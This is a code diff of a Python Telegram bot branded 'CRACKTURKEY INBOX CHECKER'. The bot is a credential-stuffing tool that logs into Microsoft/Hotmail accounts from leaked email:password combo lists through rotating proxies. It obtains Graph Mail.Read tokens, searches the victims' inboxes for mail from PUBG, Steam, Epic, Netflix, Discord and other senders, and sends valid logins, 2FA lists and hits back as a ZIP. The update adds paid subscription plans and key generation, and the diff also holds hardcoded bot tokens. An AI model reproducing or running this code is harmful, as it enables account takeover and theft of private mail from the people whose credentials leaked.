@@ -1,406 +1,556 @@
-import os
-import re
-import sys
-import time
-import json
-import random
-import threading
-import requests
-import telebot
-import concurrent.futures
-import zipfile
-from datetime import datetime
+import sys, os, re, json, time, random, threading, requests, zipfile, io, configparser
 from urllib.parse import urlparse, parse_qs
+from datetime import datetime, timedelta
+import urllib3
 from requests.adapters import HTTPAdapter
 from urllib3.util.retry import Retry
 from collections import deque
-import configparser
 
-# ---------------------------------------------------------------------------
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+# ============================================================
 # AYARLAR
-# ---------------------------------------------------------------------------
-BOT_TOKEN = "8802539702:AAEZuTohart9RA5j_laukV6iCd3F8db35oc" 
-ADMIN_ID = 7969180514               
+# ============================================================
+BOT_TOKEN = "9284156695:AAEJdakK06BTNwQ9WsxPBneHe5644GiEREU"
+ADMIN_ID = 7969180514
+ADMIN_USERNAME = "@admin"
 
-bot = telebot.TeleBot(BOT_TOKEN)
-active_scans = {}
-file_buffers = {}
+ADMIN_THREAD = 10
+KEY_FILE = "keys.json"
+USER_FILE = "users.json"
+ZIP_FILE = "Sonuclar.zip"
 
-KEYWORDS = {
-    "noreply_public@pubgmobile.com": "Pubg 1",
-    "noreply@mail.pubgmobile.com": "Pubg 2",
-    "konami-info@konami.net": "Konami",
-    "noreply@id.supercell.com": "Supercell",
-    "EA@e.ea.com": "EA",
-    "noreply@steampowered.com": "Steam",
-    "help@acct.epicgames.com": "Epic",
-    "no-reply@roblox.com": "Roblox"
+user_proxies = {}
+proxy_waiting = {}
+user_proxy_index = {}
+tarama_durdur = {}
+multi_bekleyen = {}
+bekleyen_hesaplar = {}
+keys_db = {}
+users_db = {}
+bakim_modu = False
+
+# ============================================================
+# ORİJİNAL KODDAKİ TÜM GAME EMAİLLER
+# ============================================================
+GAME_EMAILS = {
+    "supercell": {"email": "noreply@id.supercell.com", "label": "🎮 SUPERCELL"},
+    "supercell2": {"email": "no-reply@email.supercell.com", "label": "🎮 SUPERCELL2"},
+    "konami": {"email": "konami-info@konami.net", "label": "🕹️ KONAMI"},
+    "efootball_coin": {"email": None, "label": "⚽ EFOOTBALL COIN", "content_search": "eFootball™ Coin"},
+    "pubg": {"email": "noreply@pubgmobile.com", "label": "🔫 PUBG"},
+    "pubg2": {"email": "noreply@mail.pubgmobile.com", "label": "🔫 PUBG2"},
+    "pubg3": {"email": None, "label": "🔫 PUBG3", "content_search": "PUBG Mobile Shop"},
+    "ea": {"email": "EA@e.ea.com", "label": "⚽ EA"},
+    "epic": {"email": "help@acct.epicgames.com", "label": "🎯 EPIC"},
+    "steam": {"email": "noreply@steampowered.com", "label": "🎮 STEAM"},
+    "riot": {"email": "noreply@mail.accounts.riotgames.com", "label": "⚔️ RIOT"},
+    "roblox": {"email": "no-reply@roblox.com", "label": "🎲 ROBLOX"},
+    "discord": {"email": "noreply@discord.com", "label": "💬 DISCORD"},
+    "mojang": {"email": "noreply@mojang.com", "label": "⛏️ MOJANG"},
+    "tiktok": {"email": "register@account.tiktok.com", "label": "🎵 TIKTOK"},
+    "netflix": {"email": "info@account.netflix.com", "label": "🎬 NETFLIX"},
+    "g2g": {"email": "noreply@g2g.com", "label": "🛒 G2G"},
 }
 
-# ---------------------------------------------------------------------------
-# CONFIG LOADER
-# ---------------------------------------------------------------------------
-class ConfigLoader:
-    def __init__(self, config_file='config_inbox.ini'):
-        self.config_file = config_file
-        self.config = configparser.ConfigParser()
-        self.settings = {}
-        self.load_config()
+PLANS = {
+    "free": {"name": "Free", "daily_limit": 5000, "single_limit": 1500, "duration": None, "thread": 10},
+    "daily": {"name": "Daily", "daily_limit": 0, "single_limit": 3000, "duration": 24, "thread": 10},
+    "weekly": {"name": "Weekly", "daily_limit": 0, "single_limit": 5000, "duration": 168, "thread": 10},
+    "monthly": {"name": "Monthly", "daily_limit": 0, "single_limit": 7000, "duration": 720, "thread": 10},
+    "admin": {"name": "Admin", "daily_limit": 0, "single_limit": 0, "duration": None, "thread": None},
+}
 
-    def load_config(self):
-        if not os.path.exists(self.config_file): self.create_default_config()
-        try:
-            self.config.read(self.config_file, encoding='utf-8')
-            self.parse_config()
-        except:
-            self.create_default_config()
-            self.parse_config()
+# ============================================================
+# VERİTABANI VE YARDIMCI FONKSİYONLAR
+# ============================================================
+def load_db():
+    global keys_db, users_db
+    try:
+        if os.path.exists(KEY_FILE):
+            with open(KEY_FILE, 'r') as f: keys_db = json.load(f)
+    except: keys_db = {}
+    try:
+        if os.path.exists(USER_FILE):
+            with open(USER_FILE, 'r') as f: users_db = json.load(f)
+    except: users_db = {}
 
-    def create_default_config(self):
-        self.config['General'] = {'threads': '10', 'timeout': '15', 'proxies_file': 'proxies.txt'}
-        with open(self.config_file, 'w', encoding='utf-8') as f: self.config.write(f)
+def save_db():
+    try:
+        with open(KEY_FILE, 'w') as f: json.dump(keys_db, f, indent=2)
+    except: pass
+    try:
+        with open(USER_FILE, 'w') as f: json.dump(users_db, f, indent=2)
+    except: pass
 
-    def parse_config(self):
-        self.settings['threads'] = self.config.getint('General', 'threads', fallback=10)
-        self.settings['timeout'] = self.config.getint('General', 'timeout', fallback=15)
-        self.settings['proxies_file'] = self.config.get('General', 'proxies_file', fallback='proxies.txt')
+def get_user_plan(chat_id):
+    if str(chat_id) == str(ADMIN_ID): return "admin"
+    user_id = str(chat_id)
+    if user_id in users_db:
+        user_data = users_db[user_id]
+        plan = user_data.get("plan", "free")
+        key_expires = user_data.get("key_expires")
+        if plan != "free" and key_expires:
+            expiry = datetime.fromisoformat(key_expires)
+            if datetime.now() > expiry:
+                users_db[user_id]["plan"] = "free"
+                users_db[user_id]["key_expires"] = None
+                users_db[user_id]["daily_used"] = 0
+                save_db()
+                send_message(chat_id, "⚠️ YOUR PLAN HAS EXPIRED\n\n📋 New Plan: Free")
+                return "free"
+            return plan
+        return plan
+    users_db[user_id] = {"plan": "free", "daily_used": 0, "last_reset": datetime.now().strftime('%Y-%m-%d')}
+    save_db()
+    return "free"
 
-config_loader = ConfigLoader()
-CONFIG = config_loader.settings
+def get_plan_info(plan): return PLANS.get(plan, PLANS["free"])
 
-# ---------------------------------------------------------------------------
-# STATİK DEĞİŞKENLER & KAYIT FONKSİYONLARI
-# ---------------------------------------------------------------------------
-print_lock = threading.Lock()
-file_lock = threading.Lock()
-stats_lock = threading.Lock()
+def check_daily_reset(chat_id):
+    user_id = str(chat_id)
+    if user_id in users_db:
+        today = datetime.now().strftime('%Y-%m-%d')
+        if users_db[user_id].get("last_reset", today) != today:
+            users_db[user_id]["daily_used"] = 0
+            users_db[user_id]["last_reset"] = today
+            save_db()
 
-stats = {'checked': 0, 'valid': 0, 'inbox': 0, 'bad': 0, '2fa': 0, 'errors': 0}
-TOTAL_ACCOUNTS = 0
-SESSION_FOLDER = None
-start_time = time.time()
+def get_remaining_daily(chat_id):
+    check_daily_reset(chat_id)
+    plan = get_user_plan(chat_id)
+    daily_limit = get_plan_info(plan)["daily_limit"]
+    if daily_limit == 0: return 999999999
+    return daily_limit - users_db.get(str(chat_id), {}).get("daily_used", 0)
 
-def get_session_folder():
-    global SESSION_FOLDER
-    if SESSION_FOLDER is None:
-        base = "Results"
-        os.makedirs(base, exist_ok=True)
-        timestamp = datetime.now().strftime("%Y-%m-%d_%H-%M-%S")
-        SESSION_FOLDER = os.path.join(base, f"Inbox_{timestamp}")
-        os.makedirs(SESSION_FOLDER, exist_ok=True)
-        os.makedirs(os.path.join(SESSION_FOLDER, "Countries"), exist_ok=True)
-        os.makedirs(os.path.join(SESSION_FOLDER, "Keywords"), exist_ok=True)
-    return SESSION_FOLDER
+def send_message(chat_id, text, reply_markup=None):
+    try:
+        data = {"chat_id": chat_id, "text": text}
+        if reply_markup: data["reply_markup"] = json.dumps(reply_markup)
+        requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", data=data, timeout=15)
+    except: pass
 
-def save_result(filename, content):
-    folder = get_session_folder()
-    path = os.path.join(folder, filename)
-    with file_lock:
-        with open(path, 'a', encoding='utf-8') as f: f.write(content + '\n')
+def send_document(chat_id, filepath):
+    try:
+        with open(filepath, 'rb') as f:
+            requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendDocument",
+                          data={"chat_id": chat_id},
+                          files={"document": (os.path.basename(filepath), f)}, timeout=60)
+    except: pass
 
-def save_country_result(country, email, password):
-    folder = os.path.join(get_session_folder(), 'Countries')
-    path = os.path.join(folder, f"{country}.txt")
-    with file_lock:
-        with open(path, 'a', encoding='utf-8') as f: f.write(f"{email}:{password}\n")
+def download_file(file_id):
+    try:
+        file_info = requests.get(f"https://api.telegram.org/bot{BOT_TOKEN}/getFile", params={"file_id": file_id}, timeout=15).json()
+        if not file_info.get("ok"): return None
+        file_url = f"https://api.telegram.org/file/bot{BOT_TOKEN}/{file_info['result']['file_path']}"
+        return requests.get(file_url, timeout=60).text
+    except: return None
 
-def save_keyword_result(keyword, content):
-    safe_name = re.sub(r'[<>:"/\\|?*]', '_', keyword.strip()) or 'keyword'
-    path = os.path.join(get_session_folder(), 'Keywords', f"{safe_name}.txt")
-    with file_lock:
-        with open(path, 'a', encoding='utf-8') as f: f.write(content + '\n')
+def load_user_proxies(chat_id, content):
+    user_id = str(chat_id)
+    user_proxies[user_id] = []
+    user_proxy_index[user_id] = 0
+    for line in content.strip().split('\n'):
+        line = line.strip()
+        if line and not line.startswith('#'):
+            user_proxies[user_id].append(line)
+    return len(user_proxies[user_id])
 
-def format_proxy(proxy):
-    if not proxy: return None
-    proxy = proxy.strip()
-    if proxy.startswith('http'): return proxy
-    parts = proxy.split(':')
+def get_user_proxy(chat_id):
+    user_id = str(chat_id)
+    if user_id in user_proxies and user_proxies[user_id]:
+        idx = user_proxy_index.get(user_id, 0)
+        proxy = user_proxies[user_id][idx % len(user_proxies[user_id])]
+        user_proxy_index[user_id] = idx + 1
+        return proxy
+    return None
+
+def format_proxy(p):
+    if not p: return None
+    p = p.strip()
+    if "://" in p: return p
+    parts = p.split(":")
     if len(parts) == 4: return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
-    elif '@' in proxy: return f"http://{proxy}"
-    else: return f"http://{proxy}"
+    return f"http://{p}"
 
-def create_optimized_session(threads):
-    session = requests.Session()
-    pool_size = threads + 50
-    retry_strategy = Retry(total=2, backoff_factor=0.3, status_forcelist=[429, 500, 502, 503, 504], allowed_methods=["HEAD", "GET", "POST", "OPTIONS"])
-    adapter = HTTPAdapter(max_retries=retry_strategy, pool_connections=pool_size, pool_maxsize=pool_size)
-    session.mount("https://", adapter)
-    session.mount("http://", adapter)
-    return session
+def generate_key(key_type):
+    import secrets, string
+    chars = string.ascii_uppercase + string.digits
+    code = ''.join(secrets.choice(chars) for _ in range(4))
+    code2 = ''.join(secrets.choice(chars) for _ in range(4))
+    key = f"CT-{key_type.upper()}-{code}-{code2}"
+    keys_db[key] = {"type": key_type, "expires": None, "bound_to": None, "created": datetime.now().isoformat()}
+    save_db()
+    return key
 
-# ---------------------------------------------------------------------------
-# MOTOR (ORİJİNAL TÜM DETAYLARIYLA)
-# ---------------------------------------------------------------------------
+def cokludosyayukle(dosya_listesi):
+    tum_hesaplar = []
+    for dosya in dosya_listesi:
+        if not os.path.exists(dosya): continue
+        try:
+            with open(dosya, 'r', encoding='utf-8', errors='ignore') as f:
+                for l in f:
+                    if ':' in l and not l.startswith('#'):
+                        parts = l.strip().split(':', 1)
+                        if parts[0].strip() and parts[1].strip() and '@' in parts[0]:
+                            tum_hesaplar.append(f"{parts[0].strip()}:{parts[1].strip()}")
+        except: pass
+    return list(dict.fromkeys(tum_hesaplar))
+
+# ============================================================
+# YENİ INBOX CHECKER MOTORU (GRAPH API)
+# ============================================================
 class MicrosoftInboxChecker:
-    def __init__(self, email, password, proxy=None, timeout=15, threads=10):
+    def __init__(self, email, password, proxy=None):
         self.email = email
         self.password = password
         self.proxy = proxy
-        self.timeout = timeout
-        self.session = create_optimized_session(threads)
-        self.session.proxies = {'http': proxy, 'https': proxy} if proxy else None
+        self.s = requests.Session()
+        if proxy: self.s.proxies = {"http": proxy, "https": proxy}
         self.cid = None
         self.country = None
-        self.name = None
         self.sFTTag_url = 'https://login.live.com/oauth20_authorize.srf?client_id=00000000402B5328&redirect_uri=https://login.live.com/oauth20_desktop.srf&scope=service::user.auth.xboxlive.com::MBI_SSL&display=touch&response_type=token&locale=en'
 
     def get_urlPost_sFTTag(self):
-        maxretries = 3
-        attempts = 0
-        while attempts < maxretries:
+        for _ in range(3):
             try:
                 headers = {'User-Agent': "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/119.0.0.0 Safari/537.36"}
-                text = self.session.get(self.sFTTag_url, headers=headers, timeout=self.timeout, verify=False).text
-                match = re.search('value=\\\\\\"(.+?)\\\\\\"', text, re.S) or re.search('value="(.+?)"', text, re.S) or re.search("sFTTag:'(.+?)'", text, re.S)
+                text = self.s.get(self.sFTTag_url, headers=headers, timeout=15, verify=False).text
+                match = re.search('value=\\\\\\"(.+?)\\\\\\"', text, re.S) or re.search('value="(.+?)"', text, re.S)
                 if match:
                     sFTTag = match.group(1)
-                    match = re.search('"urlPost":"(.+?)"', text, re.S) or re.search("urlPost:'(.+?)'", text, re.S) or re.search('<form.*?action="(.+?)"', text, re.S)
+                    match = re.search('"urlPost":"(.+?)"', text, re.S) or re.search('<form.*?action="(.+?)"', text, re.S)
                     if match: return match.group(1).replace('&amp;', '&'), sFTTag
             except: pass
-            attempts += 1
             time.sleep(0.5)
         return None, None
-
-    def get_xbox_rps(self, urlPost, sFTTag):
-        maxretries = 3
-        tries = 0
-        while tries < maxretries:
-            try:
-                data = {'login': self.email, 'loginfmt': self.email, 'passwd': self.password, 'PPFT': sFTTag}
-                headers = {'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/91.0.4472.124"}
-                login_request = self.session.post(urlPost, data=data, headers=headers, allow_redirects=True, timeout=self.timeout, verify=False)
-                
-                if '#' in login_request.url and login_request.url != self.sFTTag_url:
-                    token = parse_qs(urlparse(login_request.url).fragment).get('access_token', ['None'])[0]
-                    if token != 'None': return 'SUCCESS'
-                
-                elif 'cancel?mkt=' in login_request.text:
-                    try:
-                        ipt = re.search(r'(?<="ipt" value=").+?(?=">)', login_request.text)
-                        pprid = re.search(r'(?<="pprid" value=").+?(?=">)', login_request.text)
-                        uaid = re.search(r'(?<="uaid" value=").+?(?=">)', login_request.text)
-                        if ipt and pprid and uaid:
-                            data = {'ipt': ipt.group(), 'pprid': pprid.group(), 'uaid': uaid.group()}
-                            action = re.search(r'(?<=id="fmHF" action=").+?(?=" )', login_request.text)
-                            if action:
-                                ret = self.session.post(action.group(), data=data, allow_redirects=True, timeout=self.timeout, verify=False)
-                                return_url = re.search(r'(?<="recoveryCancel":{"returnUrl":").+?(?=",)', ret.text)
-                                if return_url:
-                                    fin = self.session.get(return_url.group(), allow_redirects=True, timeout=self.timeout, verify=False)
-                                    if parse_qs(urlparse(fin.url).fragment).get('access_token', ['None'])[0] != 'None': return 'SUCCESS'
-                    except: pass
-                
-                elif any(v in login_request.text for v in ['recover?mkt', 'account.live.com/identity/confirm?mkt', 'Email/Confirm?mkt', '/Abuse?mkt=']):
-                    return '2FA'
-                
-                elif any(v in login_request.text.lower() for v in ['password is incorrect', "account doesn't exist", "tried to sign in too many times", 'help us protect your account']):
-                    return 'BAD'
-            except: pass
-            tries += 1
-            time.sleep(0.5)
-        return 'BAD'
 
     def login(self):
         urlPost, sFTTag = self.get_urlPost_sFTTag()
         if not urlPost or not sFTTag: return 'BAD'
-        return self.get_xbox_rps(urlPost, sFTTag)
+        try:
+            data = {'login': self.email, 'loginfmt': self.email, 'passwd': self.password, 'PPFT': sFTTag}
+            headers = {'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/91.0.4472.124"}
+            r = self.s.post(urlPost, data=data, headers=headers, allow_redirects=True, timeout=15, verify=False)
+            
+            if '#' in r.url and r.url != self.sFTTag_url:
+                token = parse_qs(urlparse(r.url).fragment).get('access_token', ['None'])[0]
+                if token != 'None': return 'SUCCESS'
+                
+            if any(v in r.text for v in ['recover?mkt', 'identity/confirm?mkt', 'Email/Confirm?mkt']):
+                return '2FA'
+            return 'BAD'
+        except: return 'ERROR'
 
     def get_graph_token(self):
         try:
             client_id = '0000000048170EF2'
-            scope = 'https://graph.microsoft.com/User.Read https://graph.microsoft.com/Mail.Read'
+            scope = 'https://graph.microsoft.com/Mail.Read'
             auth_url = f'https://login.live.com/oauth20_authorize.srf?client_id={client_id}&response_type=token&scope={scope}&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none'
-            r = self.session.get(auth_url, timeout=self.timeout, verify=False)
-            token = parse_qs(urlparse(r.url).fragment).get('access_token', [None])[0]
-            if not token:
-                auth_url = f'https://login.live.com/oauth20_authorize.srf?client_id={client_id}&response_type=token&scope=https://graph.microsoft.com/Mail.Read&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none'
-                r = self.session.get(auth_url, timeout=self.timeout, verify=False)
-                token = parse_qs(urlparse(r.url).fragment).get('access_token', [None])[0]
-            return token
+            r = self.s.get(auth_url, timeout=15, verify=False)
+            return parse_qs(urlparse(r.url).fragment).get('access_token', [None])[0]
         except: return None
 
     def get_profile_via_graph(self, token):
         try:
-            headers = {'Authorization': f'Bearer {token}', 'Content-Type': 'application/json'}
-            r = self.session.get('https://graph.microsoft.com/v1.0/me', headers=headers, timeout=10, verify=False)
+            headers = {'Authorization': f'Bearer {token}'}
+            r = self.s.get('https://graph.microsoft.com/v1.0/me', headers=headers, timeout=10, verify=False)
             if r.status_code == 200:
                 data = r.json()
-                self.country = data.get('country', data.get('mobilePhone', 'Unknown'))
-                self.name = data.get('displayName', 'Unknown')
+                self.country = data.get('country', 'Unknown')
                 return True
-            return False
-        except: return False
-
-    def get_profile_via_substrate(self):
-        try:
-            self.session.get('https://outlook.live.com/owa/', timeout=10, verify=False)
-            scope = 'https://substrate.office.com/User-Internal.ReadWrite'
-            client_id = '0000000048170EF2'
-            auth_url = f'https://login.live.com/oauth20_authorize.srf?client_id={client_id}&response_type=token&scope={scope}&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none'
-            r = self.session.get(auth_url, timeout=self.timeout, verify=False)
-            token = parse_qs(urlparse(r.url).fragment).get('access_token', [None])[0]
-            if not token: return False
-            self.cid = self.session.cookies.get('MSPCID', self.email)
-            headers = {'Authorization': f'Bearer {token}', 'X-AnchorMailbox': f'CID:{self.cid}'}
-            r = self.session.get('https://substrate.office.com/profileb2/v2.0/me/V1Profile', headers=headers, timeout=10, verify=False)
-            if r.status_code == 200:
-                data = r.json()
-                self.country = data.get('accounts', [{}])[0].get('location', 'Unknown')
-                self.name = data.get('names', [{}])[0].get('displayName', 'Unknown')
-                return True
-            return False
         except: return False
 
     def check_inbox(self):
         token = self.get_graph_token()
         if not token: return []
-        
         found_hits = []
         headers = {'Authorization': f'Bearer {token}'}
-        
-        for email_addr, label in KEYWORDS.items():
-            try:
-                url = f"https://graph.microsoft.com/v1.0/me/messages?$search=\"from:{email_addr}\"&$select=subject&$top=1"
-                r = self.session.get(url, headers=headers, timeout=10, verify=False)
-                if r.status_code == 200 and len(r.json().get('value', [])) > 0:
-                    found_hits.append(label)
-            except: pass
+        for key, data in GAME_EMAILS.items():
+            if not data.get("email") and not data.get("content_search"): continue
             
+            # Graph API Query String
+            if data.get("email"):
+                query = f'from:{data["email"]}'
+            else:
+                query = f'"{data["content_search"]}"'
+                
+            try:
+                url = f"https://graph.microsoft.com/v1.0/me/messages?$search='{query}'&$select=subject&$top=1"
+                r = self.s.get(url, headers=headers, timeout=10, verify=False)
+                if r.status_code == 200 and len(r.json().get('value', [])) > 0:
+                    found_hits.append(data['label'])
+            except: pass
         return found_hits
 
-# ---------------------------------------------------------------------------
-# İŞÇİ FONKSİYONLARI
-# ---------------------------------------------------------------------------
-def check_account(combo, index, limiter, proxies):
-    try:
-        if ':' not in combo: return
-        email, password = combo.split(':', 1)
-        proxy = format_proxy(random.choice(proxies)) if proxies else None
-        checker = MicrosoftInboxChecker(email, password, proxy, timeout=CONFIG['timeout'], threads=CONFIG['threads'])
-        status = checker.login()
-
-        if status == 'SUCCESS':
-            with stats_lock: stats['valid'] += 1
-            save_result('valid.txt', f"{email}:{password}")
-            
-            country = 'Unknown'
-            graph_token = checker.get_graph_token()
-            if graph_token and checker.get_profile_via_graph(graph_token):
-                country = checker.country or 'Unknown'
-            if country == 'Unknown' and checker.get_profile_via_substrate():
-                country = checker.country or 'Unknown'
-            
-            if country != 'Unknown': save_country_result(country, email, password)
-            
-            hits = checker.check_inbox()
-            
-            if hits:
-                hits_str = ', '.join(hits)
-                save_result('inbox.txt', f"{email}:{password} | {country} | [{hits_str}]")
-                for hit in hits:
-                    save_keyword_result(hit, f"{email}:{password} | {country} | [{hit}]")
-                with stats_lock: stats['inbox'] += 1
-                
-                bot.send_message(ADMIN_ID, f"🎯 **[HIT]**\n`{email}:{password} | {hits_str}`", parse_mode='Markdown')
-                
-        elif status == '2FA':
-            with stats_lock: stats['2fa'] += 1
-            save_result('2fa.txt', f"{email}:{password}")
-        else:
-            with stats_lock: stats['bad'] += 1
-            
-    except Exception as e:
-        with stats_lock: stats['errors'] += 1
-    finally:
-        with stats_lock: stats['checked'] += 1
-        limiter.release()
-
-# ---------------------------------------------------------------------------
-# TELEGRAM BOT MANTIĞI
-# ---------------------------------------------------------------------------
-@bot.message_handler(commands=['start'])
-def welcome(message):
-    if message.chat.id != ADMIN_ID: return
-    bot.reply_to(message, "🤖 **Hotmail Inbox Checker Bot**\n\n1. Birden fazla combo dosyası at.\n2. `/bitti` yaz.\n3. Bot duplicate'leri silip taramayı başlatsın.")
-
-@bot.message_handler(content_types=['document'])
-def handle_document(message):
-    if message.chat.id != ADMIN_ID: return
-    if message.chat.id not in file_buffers:
-        file_buffers[message.chat.id] = []
-        
-    file_info = bot.get_file(message.document.file_id)
-    downloaded = bot.download_file(file_info.file_path)
-    file_buffers[message.chat.id].append(downloaded.decode('utf-8', errors='ignore'))
-    bot.reply_to(message, f"📥 Dosya alındı. ({len(file_buffers[message.chat.id])} dosya). Bitince `/bitti` yaz.")
-
-@bot.message_handler(commands=['bitti'])
-def start_scan(message):
-    if message.chat.id != ADMIN_ID: return
-    if message.chat.id not in file_buffers or not file_buffers[message.chat.id]:
-        bot.reply_to(message, "❌ Hiç dosya atmadın.")
-        return
-        
-    bot.reply_to(message, "🔄 Dosyalar birleştiriliyor ve duplicate'ler temizleniyor...")
-    all_lines = []
-    for content in file_buffers[message.chat.id]:
-        for line in content.splitlines():
-            line = line.strip()
-            if line and ":" in line and not line.startswith("#"):
-                all_lines.append(line)
-                
-    unique_accounts = list(dict.fromkeys(all_lines))
-    del file_buffers[message.chat.id]
+# ============================================================
+# TARAMA VE RAPORLAMA (ZIP)
+# ============================================================
+def tarama_yap(chat_id, accounts, dosya_adi):
+    plan_name = get_user_plan(chat_id)
+    thread_sayisi = ADMIN_THREAD if str(chat_id) == str(ADMIN_ID) else get_plan_info(plan_name)["thread"]
     
-    if not unique_accounts:
-        bot.reply_to(message, "❌ Dosyalarda geçerli hesap bulunamadı.")
-        return
-        
-    bot.reply_to(message, f"✅ {len(unique_accounts)} benzersiz hesap. Tarama başlıyor...")
-    
-    global TOTAL_ACCOUNTS
-    TOTAL_ACCOUNTS = len(unique_accounts)
-    
-    proxies = []
-    if os.path.exists(CONFIG['proxies_file']):
-        with open(CONFIG['proxies_file'], 'r', encoding='utf-8') as f:
-            proxies = [line.strip() for line in f if line.strip()]
-            
-    accounts_deque = deque(unique_accounts)
-    thread_limiter = threading.BoundedSemaphore(CONFIG['threads'])
-    current_index = 0
-    
-    for account in accounts_deque:
-        thread_limiter.acquire() 
-        current_index += 1
-        t = threading.Thread(target=check_account, args=(account, current_index, thread_limiter, proxies))
-        t.start()
-        
-    # Tarama bitince özet ve ZIP atmak için thread
-    def finish_check():
-        while threading.active_count() > 2:
-            time.sleep(2)
-            
-        bot.send_message(ADMIN_ID, f"🏁 **Tarama Bitti!**\nValid: {stats['valid']} | Inbox: {stats['inbox']} | 2FA: {stats['2fa']} | Bad: {stats['bad']}")
-        
-        # ZIP oluşturma ve gönderme
-        zip_path = "Sonuclar.zip"
+    dogrudogru = len(accounts)
+    baslangic = time.time()
+    tarama_durdur[chat_id] = False
+
+    state = {"checked": 0, "hit": 0, "bad": 0, "twofa": 0, "errors": 0, "hits": [], "2fa_list": []}
+    lock = threading.Lock()
+    semaphore = threading.BoundedSemaphore(thread_sayisi)
+
+    sent = requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", data={"chat_id": chat_id, "text": "⚡️ Tarama Başlıyor..."}, timeout=15).json()
+    msg_id = sent["result"]["message_id"] if sent.get("ok") else None
+
+    def check_one(combo):
         try:
-            with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zf:
-                folder = get_session_folder()
-                for f_name in ['valid.txt', 'inbox.txt', '2fa.txt']:
-                    f_path = os.path.join(folder, f_name)
-                    if os.path.exists(f_path):
-                        zf.write(f_path, arcname=f_name)
-            
-            with open(zip_path, 'rb') as f:
-                bot.send_document(ADMIN_ID, f, caption="📁 İşte tarama sonuçları (ZIP)")
-            os.remove(zip_path)
+            if tarama_durdur.get(chat_id, False): return
+            email, password = combo.split(":", 1)
+            proxy_str = get_user_proxy(chat_id)
+            formatted_proxy = format_proxy(proxy_str) if proxy_str else None
+            c = MicrosoftInboxChecker(email, password, formatted_proxy)
+            status = c.login()
+
+            with lock:
+                if status == "SUCCESS":
+                    c.get_profile_via_graph(c.get_graph_token())
+                    hits = c.check_inbox()
+                    if hits:
+                        state["hit"] += 1
+                        hits_str = ", ".join(hits)
+                        line = f"{combo} | {c.country} | {hits_str}"
+                        state["hits"].append(line)
+                        print(f"[HIT] {line}", flush=True)
+                elif status == "2FA":
+                    state["twofa"] += 1
+                    state["2fa_list"].append(combo)
+                else:
+                    state["bad"] += 1
         except Exception as e:
-            bot.send_message(ADMIN_ID, f"❌ ZIP oluşturulurken hata oldu: {e}")
-    
-    threading.Thread(target=finish_check, daemon=True).start()
+            with lock: state["errors"] += 1
+        finally:
+            with lock: state["checked"] += 1
+            semaphore.release()
+
+    def progress_updater():
+        while True:
+            time.sleep(5)
+            if tarama_durdur.get(chat_id, False) or state["checked"] >= dogrudogru: break
+            
+            with lock:
+                checked, hit, twofa, bad = state["checked"], state["hit"], state["twofa"], state["bad"]
+            
+            yuzde = (checked / dogrudogru) * 100 if dogrudogru > 0 else 0
+            m = f"⚡️ Tarama Devam Ediyor!\n\n📊 İlerleme: {checked}/{dogrudogru} (%{yuzde:.0f})\n✔️ HIT: {hit}\n🔒 2FA: {twofa}\n❌ BAD: {bad}\n\n🛑 /stop"
+            if msg_id:
+                try: requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/editMessageText", data={"chat_id": chat_id, "message_id": msg_id, "text": m}, timeout=15)
+                except: pass
+
+    threading.Thread(target=progress_updater, daemon=True).start()
+
+    threads = []
+    for combo in accounts:
+        if tarama_durdur.get(chat_id, False): break
+        semaphore.acquire()
+        t = threading.Thread(target=check_one, args=(combo,))
+        t.daemon = True
+        t.start()
+        threads.append(t)
+
+    for t in threads: t.join()
+
+    try:
+        with zipfile.ZipFile(ZIP_FILE, 'w', zipfile.ZIP_DEFLATED) as zf:
+            if state["hits"]:
+                zf.writestr("inbox.txt", "\n".join(state["hits"]))
+            
+            valid_lines = [h.split(" | ")[0] for h in state["hits"]]
+            if valid_lines:
+                zf.writestr("valid.txt", "\n".join(valid_lines))
+                
+            if state["2fa_list"]:
+                zf.writestr("2fa.txt", "\n".join(state["2fa_list"]))
+    except Exception as e:
+        print(f"[ZIP ERROR] {e}", flush=True)
+
+    ozet = f"✔️ {state['hit']}x Mail Hit\n\n📊 Toplam Hit: {state['hit']}\n🔒 2FA: {state['twofa']}\n❌ BAD: {state['bad']}\n\n🔥 Hit By : {ADMIN_USERNAME}"
+    send_message(chat_id, ozet)
+
+    if os.path.exists(ZIP_FILE) and os.path.getsize(ZIP_FILE) > 0:
+        send_document(chat_id, ZIP_FILE)
+        os.remove(ZIP_FILE)
+
+# ============================================================
+# MENÜLER
+# ============================================================
+def ana_menu(chat_id):
+    if str(chat_id) == str(ADMIN_ID):
+        plan, kalan, thread = "Admin", "Unlimited", ADMIN_THREAD
+    else:
+        plan_name = get_user_plan(chat_id)
+        plan_info = get_plan_info(plan_name)
+        plan, thread = plan_info["name"], plan_info["thread"]
+        key_expires = users_db.get(str(chat_id), {}).get("key_expires")
+        if key_expires and plan != "Free":
+            remaining = datetime.fromisoformat(key_expires) - datetime.now()
+            kalan = f"{remaining.days}d {(remaining.seconds // 3600)}h"
+        else:
+            kalan = "Unlimited"
+
+    keyboard = {
+        "inline_keyboard": [
+            [{"text": "🚀 Check", "callback_data": "baslat"}, {"text": "📂 Multi Scan", "callback_data": "multi_start"}],
+            [{"text": "📊 Status", "callback_data": "durum"}, {"text": "🔑 Enter Key", "callback_data": "key_giris"}],
+            [{"text": "💰 Prices", "callback_data": "fiyatlar"}, {"text": "📡 Proxy", "callback_data": "proxy"}],
+        ]
+    }
+    if str(chat_id) == str(ADMIN_ID):
+        keyboard["inline_keyboard"].insert(0, [{"text": "⚡ Thread Settings", "callback_data": "thread_menu"}])
+        keyboard["inline_keyboard"].insert(3, [{"text": "🔑 Create Key", "callback_data": "key_olustur"}])
+
+    text = f"╔══════════════════════════════════════════════╗\n║     CRACKTURKEY INBOX CHECKER BOT            ║\n"
